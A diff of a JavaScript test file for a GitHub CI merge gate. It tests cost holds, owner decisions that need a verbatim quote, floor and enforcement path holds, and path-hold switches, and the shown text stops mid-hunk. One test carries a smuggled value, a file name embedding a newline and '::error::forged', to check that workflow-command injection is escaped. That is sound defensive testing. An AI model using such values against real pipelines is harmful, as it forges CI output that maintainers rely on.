@@ -1,27 +1,15 @@
-// Expected values come from the issue that added these holds and the gate's
-// own rules: the merge gate holds a change to a cost path
-// (babysit_risk.COST_PATHS) until the owner's cost decision, which
-// babysit_merge_policy.cost_decision reads and test_babysit_merge_cost.py
-// pins case by case. ci-status names its owner by the trusted-actor list, as
-// its cost-only review hold step does, so a review approval lifts a hold path
-// but never a cost hold. A decision binds to one pull request: one on the pull
-// request counts as it is, one on its linked issue (closing, else `Refs:`)
-// only when it names `#<number>`. It covers the head it decided, the sha of the
-// newest cost hold notice a review lane's status job recorded before it on a
-// run vetted not to change a review-lane workflow (#9635), while the head
-// branch's push history shows a run of every lane on each head pushed since
-// it before the decision (#10437), and a later head
-// only when the net change against the base branch is the same at both (owner
-// decisions Q17 c and Q18 d on #9436).
+// test-scope: docs/conventions/work-items.yaml
 import assert from "node:assert/strict";
-import { Buffer } from "node:buffer";
-import { writeFileSync } from "node:fs";
+import { spawnSync } from "node:child_process";
+import { readFileSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { test } from "node:test";
 
 import * as holdsModule from "./merge-holds.mjs";
-import { BODY_WRITERS_QUERY, CARRY_REFUSES, COMMENT_EDITED_QUERY, approvalCarry, ungatedSince, HOLD_PATH_CLASSES, HOLD_PATH_FLOOR, PULL_OPENED_QUERY, REVIEW_FLOOR, baseMergeCarry, baseMergesOnly, changeOf, mergedParents, costDecision, costHold, costNotices, decidedHead, evidenceHold, fromRest, laneChange, linkHold, main, passRefusalOf, pathHold, PIN_RE, pinHold, sameNetChange, unranHead, withPinEdit } from "./merge-holds.mjs";
+import { CARRY_REFUSES, COMMENT_EDITED_QUERY, approvalCarry, ungatedSince, HOLD_PATH_CLASSES, HOLD_PATH_FLOOR, PULL_OPENED_QUERY, REVIEW_FLOOR, baseMergeCarry, baseMergesOnly, changeOf, mergedParents, costDecision, costHold, costNotices, decidedHead, decisionGaps, evidenceHold, fromRest, holds, laneChange, laneChangeIn, linkHold, main, passRefusalOf, pathHold, PIN_RE, pinHold, sameNetChange, unranHead, withPinEdit, diffFiles, needsDiff, DIFF, wholeCompare } from "./merge-holds.mjs";
 import { tempDir } from "../../../lib/test-tmp.mjs";
+import { chain, DIFF_TEXT, LISTED, modifiedAs, PAGE_TWO } from "./capped-compare.fixture.mjs";
+import { runWithLateNonBlockingStdin } from "./race-stdin.fixture.mjs";
 
 const REPO = "owner/repo";
 const LINK = "https://github.com/owner/repo/issues/40#issuecomment-7";
@@ -30,10 +18,7 @@ const HUMANS = new Set([5]);
 const HEAD = "0123456789abcdef0123456789abcdef01234567";
 const BASE = "89abcdef0123456789abcdef0123456789abcdef";
 const OLD = "fedcba9876543210fedcba9876543210fedcba98";
-const CHECKS = { "pr-review-hosted.yml": "pr-review / claude-review-status", "pr-review-security-hosted.yml": "pr-review-security / security-review" };
-// A review lane's pull_request run on `sha`, started at `created`, whose
-// status job (or `job`) finished at `at` and recorded a hold notice naming
-// `notice`, with its head in `repo`.
+const CHECKS = { "pr-review-hosted.yml": "PR Review / review-status", "pr-review-security-hosted.yml": "PR Review Security / review-status" };
 const laneRun = (sha, at = "2026-10-22T11:00:00Z", { criteria = "cost", lane = "pr-review-hosted.yml", job = CHECKS[lane], notice = sha, created = "2026-10-22T10:30:00Z", repo = REPO } = {}) => ({
   lane,
   repo,
@@ -43,48 +28,34 @@ const laneRun = (sha, at = "2026-10-22T11:00:00Z", { criteria = "cost", lane = "
   created,
   notes: [{ annotation_level: "notice", message: `claude-lane-hold lane=claude-review sha=${notice} criteria=${criteria} label=needs-human` }],
 });
-// The head branch's history as the repository activity API lists it, newest
-// first: a push of `after` at `timestamp`.
 const push = (after, timestamp) => ({ after, timestamp, activity_type: "push", ref: "refs/heads/fix/cost" });
 const newestFirst = (moves) => [...moves].sort((a, b) => Date.parse(b.timestamp) - Date.parse(a.timestamp));
-// By default each run's head was pushed five minutes before its first status
-// job finished.
 const pushesOf = (runs) =>
   newestFirst(
     Object.entries(
       runs.reduce((first, run) => ({ ...first, [run.sha]: Math.min(first[run.sha] ?? Infinity, Date.parse(run.at)) }), {}),
     ).map(([sha, at]) => push(sha, new Date(at - 300_000).toISOString())),
   );
-// A compare answer: the pull request's files against the base.
 const TF = { filename: "infra/main.tf", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" };
 const net = (...files) => ({ files });
-// A base commit a merge of the base names as its second parent.
 const MAIN = "5".repeat(40);
-// `answer` (a compare of base...sha) with the commits a history of base
-// merges lists unless it names its own: OLD alone for OLD, OLD and a merge
-// HEAD of the base for HEAD, the head alone for any other.
 const history = (sha, answer) => {
   if (answer === null || typeof answer !== "object" || "commits" in answer || !("files" in answer)) return answer;
   const commits = [{ sha: sha === HEAD ? OLD : sha, parents: [{ sha: MAIN }] }, ...(sha === HEAD ? [{ sha: HEAD, parents: [{ sha: OLD }, { sha: MAIN }] }] : [])];
   return { ...answer, commits, total_commits: commits.length };
 };
 
+const PROOF = '\n\nOwner, verbatim: "Approve it."';
 const comment = (changes = {}) => ({
   issue_url: "https://api.github.com/repos/owner/repo/issues/40",
   user: { login: "owner-person", id: 5, type: "User" },
   performed_via_github_app: null,
-  body: "**Decision recorded.** Cost: approve the larger runner for #99.",
+  body: `**Decision recorded.** Cost: approve the larger runner for #99.${PROOF}`,
   node_id: "IC_7",
   created_at: "2026-10-22T12:00:00Z",
   ...changes,
 });
 
-// A GitHub that answers the decision reads: the pull request's creation time
-// and closing issues, the linked issue (`target`), comment 7, and its edit
-// time; then the head reads: the review lanes' `runs` on the head branch (a
-// cost notice at HEAD by default), their jobs and annotations, and a
-// `compares` answer per head against `base` (a run's head answers net(TF)
-// unless given). `fail` names a read that throws.
 function world({
   row = comment(),
   closing = [{ number: 40, repository: { nameWithOwner: REPO } }],
@@ -96,12 +67,23 @@ function world({
   compares = {},
   base = "main",
   activity = pushesOf(runs),
+  listings = {},
+  diffs = {},
+  changed,
 } = {}) {
   const reads = [];
   const answers = { ...Object.fromEntries(runs.map((run) => [run.sha, net(TF)])), ...compares };
-  const github = async (method, path, body) => {
-    // The activity API pages by the `after` cursor its Link header names,
-    // 100 entries a page; it ignores `page`.
+  const github = async (method, path, body, headers) => {
+    if (headers?.Accept === DIFF) {
+      const sha = /^\/repos\/owner\/repo\/compare\/[0-9a-f]{40}\.\.\.([0-9a-f]{40})$/.exec(path)?.[1];
+      reads.push(`diff ${sha}`);
+      if (!(sha in diffs)) throw new Error(`GET ${path} failed with status 404`);
+      return diffs[sha];
+    }
+    if (path === "/repos/owner/repo/pulls/99") {
+      reads.push("pull 99");
+      return { changed_files: changed };
+    }
     const moves = /^\/repos\/owner\/repo\/activity\?ref=refs%2Fheads%2Ffix%2Fcost&direction=desc&per_page=100(?:&after=c([0-9]+))?$/.exec(path);
     if (moves) {
       const page = Number(moves[1] ?? 1);
@@ -116,8 +98,12 @@ function world({
       const link = activity.length > page * 100 ? `<https://api.github.com/repositories/1/activity?per_page=100&after=c${page + 1}>; rel="next"` : null;
       return Object.defineProperty(rows, Symbol.for("github.link"), { value: link });
     }
-    // The base branch resolves to TIP; a merged parent against it, of
-    // which MAIN is in the base.
+    const listed = /^\/repos\/owner\/repo\/contents\/\.github\/workflows\?ref=([0-9a-f]{40})$/.exec(path)?.[1];
+    if (listed !== undefined) {
+      reads.push(`listing ${listed}`);
+      if (!(listed in listings)) throw new Error(`GET ${path} failed with status 404`);
+      return structuredClone(listings[listed]);
+    }
     if (path.startsWith("/repos/owner/repo/git/ref/heads/")) {
       reads.push("ref");
       if (fail === "ref") throw new Error("ref failed");
@@ -128,7 +114,7 @@ function world({
       reads.push(`base ${parent[1]}`);
       return { status: parent[1] === MAIN ? "ahead" : "diverged" };
     }
-    const compare = /^\/repos\/owner\/repo\/compare\/(.+)\.\.\.([0-9a-f]{40})$/.exec(path);
+    const compare = /^\/repos\/owner\/repo\/compare\/(.+)\.\.\.([0-9a-f]{40})(?:\?per_page=100&page=([0-9]+))?$/.exec(path);
     const listing = /^\/repos\/owner\/repo\/actions\/workflows\/([a-z-]+\.yml)\/runs\?event=pull_request&branch=fix%2Fcost&per_page=100&page=1$/.exec(path);
     const jobs = /^\/repos\/owner\/repo\/actions\/runs\/([0-9]+)\/jobs\?filter=all&per_page=100&page=1$/.exec(path);
     const notes = /^\/repos\/owner\/repo\/check-runs\/([0-9]+)\/annotations\?per_page=100&page=1$/.exec(path);
@@ -144,7 +130,7 @@ function world({
               : notes
                 ? `notes ${notes[1]}`
                 : compare
-                  ? `compare ${compare[2]}`
+                  ? `compare ${compare[2]}${compare[3] ? ` page ${compare[3]}` : ""}`
                   : `${method} ${path}`;
     reads.push(read);
     if (read === fail) {
@@ -161,13 +147,14 @@ function world({
       return runs[Number(notes[1]) - 1].notes;
     }
     if (compare) {
-      // Every compare, the lane-change vet's and the carry's, names the
-      // base's tip commit, never the branch.
       assert.equal(compare[1], TIP);
       if (!(compare[2] in answers)) {
         throw new Error("no such commit");
       }
-      return history(compare[2], answers[compare[2]]);
+      const answer = history(compare[2], answers[compare[2]]);
+      if (!Array.isArray(answer?.commits)) return answer;
+      const page = Number(compare[3] ?? 0);
+      return { ...answer, commits: page ? answer.commits.slice((page - 1) * 100, page * 100) : answer.commits.slice(0, 250) };
     }
     if (read === "pull") {
       assert.deepEqual(body.variables, { owner: "owner", name: "repo", number: 99 });
@@ -216,30 +203,28 @@ test("an owner decision on the closing issue, linked from the body, clears the c
 
 test("one on the pull request itself clears with no check against the pull request's time and no #number", async () => {
   const own = "https://github.com/owner/repo/pull/99#issuecomment-7";
-  const row = comment({ issue_url: "https://api.github.com/repos/owner/repo/issues/99", created_at: "2026-10-21T09:00:00Z", body: "**Decision recorded.** Cost: approve it." });
+  const row = comment({ issue_url: "https://api.github.com/repos/owner/repo/issues/99", created_at: "2026-10-21T09:00:00Z", body: `**Decision recorded.** Cost: approve it.${PROOF}`});
   assert.equal((await decide(own, { row, closing: [], runs: [laneRun(HEAD, "2026-10-21T08:00:00Z", { created: "2026-10-21T07:50:00Z" })] })).link, own);
-  // With no time it decides no head, so it carries to none.
   assert.equal((await decide(own, { row: { ...row, created_at: null }, closing: [] })).link, null);
 });
 
 test("one on the linked issue clears only when its text names the pull request", async () => {
   for (const text of ["for #99.", "(#99)", "#99", "see #99, then"]) {
-    assert.equal((await decide(undefined, { row: comment({ body: `**Decision recorded.** Cost: approve ${text}` }) })).link, LINK, text);
+    assert.equal((await decide(undefined, { row: comment({ body: `**Decision recorded.** Cost: approve ${text}${PROOF}` }) })).link, LINK, text);
   }
   for (const text of ["for another change.", "for #98.", "for #990.", "for owner/repo#99.", "for x#99.", "for pull 99.", "for &#99;", "for ##99."]) {
-    assert.equal((await decide(undefined, { row: comment({ body: `**Decision recorded.** Cost: approve ${text}` }) })).link, null, text);
+    assert.equal((await decide(undefined, { row: comment({ body: `**Decision recorded.** Cost: approve ${text}${PROOF}` }) })).link, null, text);
   }
 });
 
 test("with no closing issue, one on the issue the Refs line names counts the same way", async () => {
   const refs = `Refs: #40\n\nCost decision: ${LINK}\n`;
   assert.equal((await decide(refs, { closing: [] })).link, LINK);
-  const unnamed = comment({ body: "**Decision recorded.** Cost: approve the larger runner." });
+  const unnamed = comment({ body: `**Decision recorded.** Cost: approve the larger runner.${PROOF}` });
   assert.equal((await decide(refs, { closing: [], row: unnamed })).link, null);
   for (const body of [`Refs: #41\n\n${LINK}`, `Refs: #40\nRefs: #41\n\n${LINK}`, `Refs: #40, #41\n\n${LINK}`, `\`\`\`\nRefs: #40\n\`\`\`\n\n${LINK}`, `<!-- Refs: #40 -->\n\n${LINK}`]) {
     assert.equal((await decide(body, { closing: [] })).link, null, body);
   }
-  // A closing issue wins over the Refs line, as babysit's _linked_issue reads it.
   assert.equal((await decide(refs, { closing: [{ number: 12, repository: { nameWithOwner: REPO } }] })).link, null);
 });
 
@@ -250,9 +235,8 @@ test("a Refs number that names a pull request, or cannot be read, consults no is
   assert.deepEqual(reads, ["pull", "GET /repos/owner/repo/issues/40"]);
   assert.equal((await decide(refs, { closing: [], target: { number: 41 } })).link, null);
   assert.equal((await decide(refs, { closing: [], fail: "GET /repos/owner/repo/issues/40" })).link, null);
-  // The pull request's own decision still counts, with no read of the Refs target.
   const own = "https://github.com/owner/repo/pull/99#issuecomment-7";
-  const row = comment({ issue_url: "https://api.github.com/repos/owner/repo/issues/99", body: "**Decision recorded.** Cost: approve it." });
+  const row = comment({ issue_url: "https://api.github.com/repos/owner/repo/issues/99", body: `**Decision recorded.** Cost: approve it.${PROOF}`});
   const mine = await decide(`Refs: #40\n\n${own}\n`, { closing: [], row, target: { number: 40, pull_request: {} } });
   assert.equal(mine.link, own);
   assert.ok(!mine.reads.includes("GET /repos/owner/repo/issues/40"));
@@ -301,7 +285,62 @@ test("each failing condition of the gate's rule clears nothing", async () => {
 });
 
 test("a decision line after leading blank lines still counts", async () => {
-  assert.equal((await decide(undefined, { row: comment({ body: "\n  **Decision recorded.**\tCost: yes for #99" }) })).link, LINK);
+  assert.equal((await decide(undefined, { row: comment({ body: `\n  **Decision recorded.**\tCost: yes for #99${PROOF}` }) })).link, LINK);
+});
+
+test("a cost decision clears only with a verbatim owner quote, and says when it lacks one", async () => {
+  const lacks = async (body) => {
+    const missing = [];
+    const { github } = world({ row: comment({ body }) });
+    const link = await costDecision(github, REPO, 99, `Closes #40\n\n${LINK}`, HUMANS, HEAD, github, missing);
+    return { link, missing };
+  };
+  const line = "**Decision recorded.** Cost: approve it for #99.";
+  const quote = 'Owner, verbatim: "Approve it."';
+  assert.deepEqual(await lacks(`${line}\n${quote}`), { link: LINK, missing: [] });
+  for (const text of ['Owner\'s answer, verbatim: "yes go w/ recommendations"', 'Owner, typed in a session, verbatim: "Go with recommendations."']) {
+    assert.equal((await lacks(`${line}\n${text}`)).link, LINK, text);
+  }
+  const noQuote = await lacks(line);
+  assert.equal(noQuote.link, null);
+  assert.equal(noQuote.missing.length, 1);
+  assert.match(noQuote.missing[0], /verbatim/);
+  for (const text of ['verbatim: ""', 'verbatim: "  "', "verbatim: yes", 'verbatim:\n"yes"', `<!-- ${quote} -->`, 'Owner, quoted: "yes"', 'The owner, verbatim as typed: "yes"']) {
+    assert.equal((await lacks(`${line}\n${text}`)).link, null, text);
+  }
+  const missing = [];
+  const { github } = world({ row: comment({ body: line, performed_via_github_app: { slug: "x" } }) });
+  assert.equal(await costDecision(github, REPO, 99, `Closes #40\n\n${LINK}`, HUMANS, HEAD, github, missing), null);
+  assert.deepEqual(missing, []);
+});
+
+test("the quote only tightens: with it present, every older failing condition still holds", async () => {
+  for (const [name, options] of Object.entries({
+    "posted through an App": { row: comment({ performed_via_github_app: { slug: "cursor" } }) },
+    edited: { node: { lastEditedAt: "2026-10-22T13:00:00Z" } },
+    "a bot": { row: comment({ user: { login: "owner-person", id: 5, type: "Bot" } }) },
+    "someone not listed": { row: comment({ user: { login: "someone", id: 6, type: "User" } }) },
+    "no cost marker": { row: comment({ body: `**Decision recorded.** Option 2.${PROOF}` }) },
+  })) {
+    assert.match(comment(options.row ?? {}).body, /verbatim: "/, name);
+    assert.equal((await decide(undefined, options)).link, null, name);
+  }
+  assert.equal((await decide()).link, LINK);
+  assert.equal((await decide(undefined, { row: comment({ body: "**Decision recorded.** Cost: approve the larger runner for #99." }) })).link, null);
+});
+
+test("decisionGaps reads outside HTML comments and names each gap once", () => {
+  assert.deepEqual(decisionGaps('x\nverbatim: "y"'), []);
+  assert.equal(decisionGaps('<!-- verbatim: "y" -->').length, 1);
+  assert.equal(decisionGaps(null).length, 1);
+});
+
+test("the cost hold's reason names what the linked decision comment lacks", () => {
+  const [reason] = holds(["infra/main.tf"], [], [], null, true, ["a verbatim quote"]);
+  assert.match(reason, /the owner's words quoted verbatim/);
+  assert.match(reason, /the linked decision comment lacks a verbatim quote$/);
+  assert.doesNotMatch(holds(["infra/main.tf"], [], [], null)[0], /lacks/);
+  assert.deepEqual(holds(["infra/main.tf"], [], [], LINK), []);
 });
 
 test("costHold holds a cost path, case-folded, until a decision", () => {
@@ -309,20 +348,18 @@ test("costHold holds a cost path, case-folded, until a decision", () => {
     assert.match(costHold([path], null), new RegExp(`it changes ${path.replaceAll(".", "\\.")}, a cost path`), path);
     assert.equal(costHold([path], LINK), null, path);
   }
-  // Owner ruling 2026-10-24: a model or effort default is no real charge.
   assert.equal(costHold(["docs/a.md", "plugins/multi-agent/reference/defaults.yaml", "Pulumi.md"], null), null);
   assert.equal(costHold(null, null), null);
 });
 
-// ci-status: merge-holds.mjs's command line on the live files, as the
-// workflow step runs it, with a GitHub for the decision reads.
-// A `files` entry is a path, or a files API row; `denied` is the config's
-// denied paths; `writers` answers BODY_WRITERS_QUERY, or "fail"; `list`
-// maps a ref (BASE, HEAD) to the trusted-actor list's text there.
-// `queue` adds the merge queue's verdict inputs: { verdicts, link, evidence },
-// each written as given (a string as it is), `evidence` left out when undefined.
-function ci(files, { reviews = [], body = "Closes #40", options, denied = [], writers = "fail", head = HEAD, list = {}, queue } = {}) {
+const BASELINE = "docs/upstream/claude-code-native-surfaces.min.json";
+const SWITCHES_ON = Object.freeze({ PATH_HOLDS: "true", PIN_HOLDS: "true", VERIFY_APPROVAL_LIFT: "true" });
+function ci(files, { reviews = [], body = "Closes #40", options, denied = [], head = HEAD, queue, pull, baselineFile = BASELINE, switches = SWITCHES_ON } = {}) {
   const dir = tempDir("merge-holds-");
+  const env = { ...switches, ...(pull === undefined ? {} : { BABYSIT_VERIFY_PULL: join(dir, "pull"), LANES_APP_ID: "9", ...(baselineFile === null ? {} : { BASELINE_FILE: baselineFile }) }) };
+  if (pull !== undefined) {
+    writeFileSync(join(dir, "pull"), JSON.stringify(pull));
+  }
   writeFileSync(join(dir, "body"), body);
   writeFileSync(join(dir, "discussion"), reviews.map((row) => JSON.stringify(row)).join("\n"));
   writeFileSync(join(dir, "actors"), JSON.stringify({ actors: [{ kind: "human", login: "owner-person", id: 5 }] }));
@@ -339,29 +376,11 @@ function ci(files, { reviews = [], body = "Closes #40", options, denied = [], wr
       argv.push(join(dir, "evidence"));
     }
   }
-  const { github: decisions } = world(options);
-  const github = async (method, path, data) => {
-    const listed = /^\/repos\/owner\/repo\/contents\/\.github\/standards\/trusted-actors\/trusted-actors\.json\?ref=([0-9a-f]{40})$/.exec(path);
-    if (listed) {
-      assert.equal(method, "GET");
-      if (!(listed[1] in list)) {
-        throw new Error("not found");
-      }
-      return { type: "file", encoding: "base64", content: Buffer.from(list[listed[1]]).toString("base64") };
-    }
-    if (data?.query !== BODY_WRITERS_QUERY) {
-      return decisions(method, path, data);
-    }
-    assert.deepEqual(data.variables, { owner: "owner", name: "repo", number: 99 });
-    if (writers === "fail") {
-      throw new Error("unreadable");
-    }
-    return { data: { repository: { pullRequest: writers } } };
-  };
+  const { github } = world(options);
   const lines = [];
   const log = console.log;
   console.log = (line) => lines.push(line);
-  return main(argv, { env: { GITHUB_REPOSITORY: REPO, BASE_SHA: BASE }, github }).then(
+  return main(argv, { env: { GITHUB_REPOSITORY: REPO, BASE_SHA: BASE, ...env }, github }).then(
     (code) => {
       console.log = log;
       return { code, out: lines.join("\n") };
@@ -374,17 +393,8 @@ function ci(files, { reviews = [], body = "Closes #40", options, denied = [], wr
 }
 const approve = { user: { login: "owner-person", id: 5, type: "User" }, state: "APPROVED", commit_id: HEAD, submitted_at: "2026-10-23T11:00:00Z" };
 
-// Owner direction 2026-10-24: a trusted path alone holds nothing, and a
-// manifest change is the security lane's finding, not a hold; a configured
-// denied path still holds. Owner decision Q-FLOOR (B) keeps a narrow floor:
-// resolve-config, request-lane-token, check-trusted-trigger,
-// check-kill-switch, the rate guard, CODEOWNERS and .gitmodules hold with no
-// configured glob, and so do the files that enforce it (owner decision
-// Q-ENFORCE (A)); a trusted person's approval of the head lifts them as it
-// lifts a configured one. Owner decision Q26 option B: only the `trust` and
-// `gate` entries hold here; an `enforcement` one is the merge gate's, which a
-// clean security review bound to the head clears (ENFORCEMENT_FILES).
 const FLOOR_FILES = [
+  "plugins/source-control/skills/babysit-prs/scripts/babysit_verify_evidence.py",
   ".github/actions/resolve-config/resolve.mjs",
   ".github/actions/Resolve-Config/lane-rules.json",
   ".github/actions/request-lane-token/action.yml",
@@ -400,28 +410,29 @@ const FLOOR_FILES = [
   ".github/scripts/pr-merge/enable-auto-merge.mjs",
   ".github/scripts/pr-merge/superseded.mjs",
   ".github/scripts/pr-merge/clear-escalations.mjs",
+  ".github/scripts/pr-merge/verifier.mjs",
   ".github/scripts/pr-merge/gate-check.mjs",
   ".github/scripts/pr-merge/who.mjs",
-  ".github/scripts/pr-merge/rate-stop.bash",
-  ".github/scripts/pr-merge/retry-call.bash",
+  ".github/scripts/pr-require-checks/rate-stop.bash",
+  ".github/scripts/pr-require-checks/retry-call.bash",
   "plugins/source-control/skills/babysit-prs/scripts/babysit_merge.py",
   "plugins/source-control/skills/babysit-prs/scripts/babysit_merge_policy.py",
-  "plugins/source-control/skills/babysit-prs/scripts/babysit_risk.py",
+  "plugins/source-control/skills/babysit-prs/scripts/diff_risk.py",
   "plugins/source-control/skills/babysit-prs/scripts/babysit_review_evidence.py",
   "docs/conventions/pr-pipeline.yaml",
 ];
 const ENFORCEMENT_FILES = [
-  "plugins/source-control/skills/babysit-prs/scripts/babysit_verify_evidence.py",
+  "plugins/source-control/skills/babysit-prs/scripts/babysit_whole_review.py",
   "plugins/source-control/skills/babysit-prs/scripts/babysit_gh.py",
   ".github/scripts/pr-unblock/address-feedback.mjs",
   ".github/scripts/pr-unblock/escalation-routes.mjs",
   ".github/scripts/pr-unblock/escalation-routes.json",
   ".github/scripts/pr-unblock/gate-source.mjs",
   ".github/scripts/pr-unblock/thread-scope.mjs",
-  ".github/scripts/pr-unblock/retry-fetch.mjs",
+  ".github/scripts/lib/retry-fetch.mjs",
   ".github/scripts/work-resolve-issue/report-outcome.mjs",
   ".github/scripts/work-resolve-issue/limits.mjs",
-  ".github/scripts/work-resolve-issue/retry-fetch.mjs",
+  ".github/scripts/lib/lane-hold-marker.mjs",
   ".github/scripts/pr-unblock/report-escalation.sh",
   ".github/scripts/pr-unblock/adjudicate-feedback.mjs",
   ".github/scripts/pr-unblock/publish-feedback.mjs",
@@ -430,7 +441,8 @@ const ENFORCEMENT_FILES = [
   ".github/scripts/apply-patch/apply-patch.mjs",
   ".github/scripts/apply-patch/predicates.mjs",
   ".github/scripts/apply-patch/protected-paths.mjs",
-  ".github/scripts/apply-patch/retry-fetch.mjs",
+  ".github/scripts/lib/run-main.mjs",
+  ".github/scripts/lib/github-rest.mjs",
   ".github/scripts/pr-unblock/fix-ci-context.mjs",
   ".github/scripts/maintenance-reconcile-lost-runs/infra-failure.mjs",
   ".github/scripts/work-resolve-issue/stop-routes.json",
@@ -451,11 +463,29 @@ test("ci-status leaves an enforcement path to the merge gate's security review",
     const passed = await ci([{ filename: path, status: "modified" }]);
     assert.equal(passed.code, 0, `${path}: ${passed.out}`);
   }
-  // Beside a gate path it still holds on that one.
   const both = await ci([{ filename: ENFORCEMENT_FILES[0], status: "modified" }, { filename: ".github/scripts/pr-merge/who.mjs", status: "modified" }]);
   assert.equal(both.code, 1, both.out);
   assert.ok(both.out.includes("it changes .github/scripts/pr-merge/who.mjs, a hold path"), both.out);
 });
+test("a held file name from the PR head cannot start its own workflow command line", async () => {
+  const held = await ci([{ filename: ".github/actions/resolve-config/a%\n::error::forged", status: "modified" }]);
+  assert.equal(held.code, 1, held.out);
+  assert.doesNotMatch(held.out, /^::error::forged/m);
+  assert.ok(held.out.includes(".github/actions/resolve-config/a%25%0A::error::forged"), held.out);
+});
+
+test("with merge.diff-check.path-holds absent, unreadable or false, no path holds, an unread list included, and each skip is logged", async () => {
+  const path = ".github/scripts/pr-merge/who.mjs";
+  for (const switches of [{}, { PATH_HOLDS: "false" }, { PATH_HOLDS: "" }, { PATH_HOLDS: "yes" }]) {
+    const passed = await ci([{ filename: path, status: "modified" }], { switches });
+    assert.equal(passed.code, 0, `${JSON.stringify(switches)}: ${passed.out}`);
+    assert.ok(passed.out.includes(`#99: path holds are off (merge.diff-check.path-holds), so nothing holds it for this: it changes ${path}, a hold path.`), passed.out);
+  }
+  assert.equal(holdsModule.pathHoldKind(null, null, false), null, "an unread file and hold-path list hold nothing while off");
+  assert.equal(holdsModule.pathHoldKind([path], [], false), null);
+  assert.equal(holdsModule.pathHoldKind(null, [], true)?.kind, "unread", "on, an unread file list still holds");
+});
+
 test("ci-status holds each floor path with no configured glob, until a trusted person approves the head", async () => {
   for (const path of FLOOR_FILES) {
     const held = await ci([{ filename: path, status: "modified" }]);
@@ -484,61 +514,31 @@ test("ci-status holds no other trusted path or manifest change, only a configure
   ]) {
     const passed = await ci([{ filename: path, status: "modified" }]);
     assert.equal(passed.code, 0, `${path}: ${passed.out}`);
-    assert.match(passed.out, /no member veto and no hold path\./);
+    assert.match(passed.out, /no hold path\./);
   }
   const held = await ci([{ filename: "docs/held.md", status: "modified" }], { denied: ["docs/held.md"] });
   assert.equal(held.code, 1);
   assert.match(held.out, /it changes docs\/held\.md, a hold path/);
 });
 
-// The trust gate (babysit_risk._actors_widened, owner direction 2026-10-24):
-// a change that adds or widens an entry of the trusted-actor list waits for
-// the owner, and one that only removes entries does not. ci-status has no
-// bypass, so the owner's approval of the head lifts it, as it lifts a hold
-// path.
-const ACTORS = ".github/standards/trusted-actors/trusted-actors.json";
-const KYLE = { id: 1, login: "kyle", kind: "human" };
-const LANES = { id: 2, login: "lanes[bot]", kind: "bot" };
-const listOf = (...actors) => `${JSON.stringify({ version: 1, actors }, null, 2)}\n`;
-test("ci-status holds a trusted-actor list widening until a trusted person approves the head, and passes a removal", async () => {
-  const modified = [{ filename: ACTORS, status: "modified" }];
-  const list = { [BASE]: listOf(KYLE), [HEAD]: listOf(KYLE, LANES) };
-  const widened = await ci(modified, { list });
-  assert.equal(widened.code, 1, widened.out);
-  assert.match(widened.out, /it widens the trusted-actor list \(\.github\/standards\/trusted-actors\/trusted-actors\.json: entries added or changed: .*lanes\[bot\].*\); an approving review of this head by a person on the trusted-actor list lifts it/);
-  const approved = await ci(modified, { list, reviews: [approve] });
-  assert.equal(approved.code, 0, approved.out);
-  assert.match(approved.out, /owner-person approved this head, which lifts its trusted-actor list hold/);
-  const stranger = { ...approve, user: { login: "stranger", id: 9, type: "User" } };
-  assert.equal((await ci(modified, { list, reviews: [stranger] })).code, 1);
-  const changed = await ci(modified, { list: { [BASE]: listOf(KYLE, LANES), [HEAD]: listOf(KYLE, { ...LANES, kind: "human" }) } });
-  assert.equal(changed.code, 1, changed.out);
-  const removed = await ci(modified, { list: { [BASE]: listOf(KYLE, LANES), [HEAD]: listOf(KYLE) } });
-  assert.equal(removed.code, 0, removed.out);
-  assert.match(removed.out, /no member veto and no hold path\./);
-  // A side that does not read, a repeated key, or a rename holds.
-  assert.equal((await ci(modified, { list: { [BASE]: listOf(KYLE, LANES) } })).code, 1);
-  assert.equal((await ci(modified, { list: { [BASE]: listOf(KYLE, LANES), [HEAD]: listOf(KYLE).replace('"version": 1', '"version": 1, "version": 1') } })).code, 1);
-  assert.equal((await ci([[ACTORS, ".github/standards/trusted-actors/old.json", "renamed"]], { list: { [BASE]: listOf(KYLE), [HEAD]: listOf(KYLE) } })).code, 1);
+test("ci-status holds no change to the retired synced trusted-actor list path: the list is read from standards", async () => {
+  const path = ".github/standards/trusted-actors/trusted-actors.json";
+  for (const change of [{ filename: path, status: "modified" }, { filename: path, status: "added" }, [path, ".github/standards/trusted-actors/old.json", "renamed"]]) {
+    const passed = await ci([change]);
+    assert.equal(passed.code, 0, passed.out);
+    assert.match(passed.out, /no hold path\./);
+  }
 });
 
-// ci-status judges no body hold text, whoever wrote it: the lanes App's hold
-// line puts on `do-not-merge`. A hold path or a member's veto beside it holds.
-test("ci-status holds no body hold text, even a person's; a hold path or a member's veto still holds", async () => {
+test("ci-status holds on no body text or member comment; a hold path still holds", async () => {
   const body = "Closes #40\n\nHold: wait for the release.\n\ndo not merge";
-  const person = { __typename: "User" };
-  const written = await ci(["docs/a.md"], { body, writers: { author: person, userContentEdits: { totalCount: 0, nodes: [] } } });
+  const veto = { id: 1, user: { login: "kyle", id: 7, type: "User" }, author_association: "MEMBER", created_at: "2026-10-23T10:00:00Z", body: "Please do not merge this yet." };
+  const written = await ci(["docs/a.md"], { body, reviews: [veto] });
   assert.equal(written.code, 0, written.out);
   assert.match(written.out, /^#99: no member veto and no hold path\.$/m);
-  const pathed = await ci(["docs/held.md"], { body, denied: ["docs/held.md"] });
+  const pathed = await ci(["docs/held.md"], { body, reviews: [veto], denied: ["docs/held.md"] });
   assert.equal(pathed.code, 1, pathed.out);
   assert.match(pathed.out, /it changes docs\/held\.md, a hold path/);
-  assert.doesNotMatch(pathed.out, /its body holds it/);
-  const veto = { id: 1, user: { login: "kyle", id: 7, type: "User" }, author_association: "MEMBER", created_at: "2026-10-23T10:00:00Z", body: "Please do not merge this yet." };
-  const vetoed = await ci(["docs/a.md"], { body, reviews: [veto] });
-  assert.equal(vetoed.code, 1, vetoed.out);
-  assert.match(vetoed.out, /kyle asked not to merge it/);
-  assert.doesNotMatch(vetoed.out, /its body holds it/);
 });
 
 test("ci-status holds a cost path that an approval does not lift, and the owner's decision does", async () => {
@@ -550,25 +550,23 @@ test("ci-status holds a cost path that an approval does not lift, and the owner'
   assert.match(approved.out, /a cost path/);
   const decided = await ci(["infra/main.tf"], { body: `Closes #40\n\n${LINK}` });
   assert.equal(decided.code, 0, decided.out);
-  assert.match(decided.out, /no member veto and no hold path\./);
+  assert.match(decided.out, /no hold path\./);
